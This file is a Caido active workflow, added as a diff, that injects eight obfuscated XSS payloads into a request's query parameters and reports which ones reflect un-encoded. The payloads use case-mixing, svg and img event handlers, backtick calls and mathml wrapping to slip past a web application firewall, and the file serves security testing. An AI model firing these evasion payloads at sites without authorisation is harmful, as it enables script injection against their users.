@@ -1,0 +1,91 @@
+{
+  "description": "When a plain payload is blocked/encoded, this tries obfuscated variants (case-mix, no-space, no-parens, backtick, entity, unicode, SVG/mathML tags) and reports which bypass REFLECTS un-encoded \u2014 telling you the filter's gap.",
+  "edition": 2,
+  "graph": {
+    "edges": [
+      {
+        "source": {
+          "exec_alias": "exec",
+          "node_id": 0
+        },
+        "target": {
+          "exec_alias": "exec",
+          "node_id": 2
+        }
+      },
+      {
+        "source": {
+          "exec_alias": "exec",
+          "node_id": 2
+        },
+        "target": {
+          "exec_alias": "exec",
+          "node_id": 1
+        }
+      }
+    ],
+    "nodes": [
+      {
+        "alias": "active_start",
+        "definition_id": "caido/active-start",
+        "display": {
+          "x": 80,
+          "y": 40
+        },
+        "id": 0,
+        "inputs": [],
+        "name": "Active Start",
+        "version": "0.1.0"
+      },
+      {
+        "alias": "active_end",
+        "definition_id": "caido/active-end",
+        "display": {
+          "x": 80,
+          "y": 340
+        },
+        "id": 1,
+        "inputs": [],
+        "name": "Active End",
+        "version": "0.1.0"
+      },
+      {
+        "alias": "javascript",
+        "definition_id": "caido/http-code-js",
+        "display": {
+          "x": 80,
+          "y": 180
+        },
+        "id": 2,
+        "inputs": [
+          {
+            "alias": "request",
+            "value": {
+              "data": "$active_start.request",
+              "kind": "ref"
+            }
+          },
+          {
+            "alias": "response",
+            "value": {
+              "data": "$active_start.response",
+              "kind": "ref"
+            }
+          },
+          {
+            "alias": "code",
+            "value": {
+              "data": "/**\n * ============================================================================\n *  ACTIVE WORKFLOW \u2014 XSS Variant: WAF / Filter Bypass\n * ============================================================================\n *  WHAT IT DOES\n *    When a plain payload is blocked/encoded, this tries obfuscated variants\n *    (case-mix, no-space, no-parens, backtick, entity, unicode, SVG/mathML tags)\n *    and reports which bypass REFLECTS un-encoded \u2014 telling you the filter's gap.\n *\n *  HOW TO RUN  (ACTIVE \u2014 right-click a request)\n * ============================================================================\n */\nexport async function run({ request }, sdk) {\n  if (!request) { sdk.console.log(\"no request\"); return; }\n  const rid = Math.random().toString(36).slice(2, 8);\n  const m = \"wb\" + rid;\n  const payloads = [\n    `${m}<sCrIpT>alert(${rid})</sCrIpT>`,                       // case-mix\n    `${m}<svg/onload=alert(${rid})>`,                            // slash instead of space\n    `${m}<svg onload=alert\\`${rid}\\`>`,                          // backtick call, no parens\n    `${m}<img src=x onerror=alert(${rid})>`,                     // img vector\n    `${m}<x onclick=alert(${rid})>click`,                        // uncommon tag + handler\n    `${m}<svg><animate onbegin=alert(${rid}) attributeName=x dur=1s>`, // animate\n    `${m}<math><mtext></mtext><script>alert(${rid})</script>`,  // mathml wrap\n    `${m}%3Csvg%20onload%3Dalert(${rid})%3E`,                    // pre-url-encoded\n  ];\n  const bodyStr = (b) => { try { if (b && b.toText) return b.toText(); if (b && b.toRaw) return sdk.asString(b.toRaw()); return b ? sdk.asString(b) : \"\"; } catch (e) { return \"\"; } };\n  const params = (request.getQuery() || \"\").split(\"&\").filter(Boolean).map((p) => p.split(\"=\")[0]);\n  if (!params.length) { sdk.console.log(\"WAF-bypass XSS: no query params.\"); return; }\n  const send = async (name, pl) => {\n    const spec = request.toSpec();\n    const parts = (request.getQuery() || \"\").split(\"&\").filter(Boolean);\n    let done = false;\n    const q = parts.map((p) => { const n = p.split(\"=\")[0]; if (n === name) { done = true; return n + \"=\" + encodeURIComponent(pl); } return p; });\n    if (!done) q.push(name + \"=\" + encodeURIComponent(pl));\n    try { spec.setQuery(q.join(\"&\")); } catch (e) { try { spec.setPath(request.getPath() + \"?\" + q.join(\"&\")); } catch (e2) {} }\n    return sdk.requests.send(spec);\n  };\n  let hit = false;\n  for (const name of params) for (const pl of payloads) {\n    let res; try { res = await send(name, pl); } catch (e) { continue; }\n    const code = res.response.getCode();\n    const body = bodyStr(res.response.getBody());\n    if (code === 403 || code === 406 || code === 429) { sdk.console.log(`[XSS/waf] \"${name}\" blocked (${code}) for: ${pl.slice(0,40)}`); continue; }\n    // Strip our marker prefix to compare the dangerous remainder.\n    const danger = pl.slice(m.length);\n    if (body && body.indexOf(danger) !== -1) {\n      hit = true;\n      sdk.console.log(`[XSS/waf] BYPASS on \"${name}\": ${pl}`);\n      await sdk.findings.create({ title: `XSS filter bypass \u2014 \"${name}\"`, description: `Parameter \"${name}\" on ${request.getMethod()} ${request.getPath()} (${request.getHost()}) let an obfuscated XSS payload through un-encoded:\\n  ${pl}\\nThe filter/WAF has a gap. Confirm in a browser. See payloads/xss/waf-bypass.txt + csp-bypass.txt.`, reporter: \"Active: XSS WAF Bypass\", request: res.request });\n      break;\n    }\n  }\n  if (!hit) sdk.console.log(\"WAF-bypass XSS: no obfuscated variant reflected un-encoded.\");\n}\n",
+              "kind": "string"
+            }
+          }
+        ],
+        "name": "Javascript",
+        "version": "0.1.0"
+      }
+    ]
+  },
+  "id": "9c5842e0-9319-4585-b680-7efd5a068511",
+  "kind": "active",
+  "name": "XSS Variant: WAF / Filter Bypass"
+}
